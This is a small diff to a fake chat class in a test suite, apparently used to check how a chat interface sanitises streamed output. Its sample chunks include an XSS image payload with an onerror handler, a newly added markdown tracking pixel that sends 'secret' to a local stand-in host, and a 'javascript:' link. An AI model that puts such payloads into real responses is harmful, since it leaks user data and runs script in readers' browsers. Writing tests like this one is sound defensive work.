@@ -169,6 +169,7 @@ class FakeChat:
                 "| n | cost |\n|---|---|\n| 8 | 3 |\n\n",
                 "```python\nprint('hi')\n```\n\n",
                 '<img src="x" onerror="window.__xss = 1">',
+                "\n\n![pixel](http://127.0.0.1:9/track.png?d=secret) and [bad](javascript:alert(1))\n",
             ):
                 yield part
             return
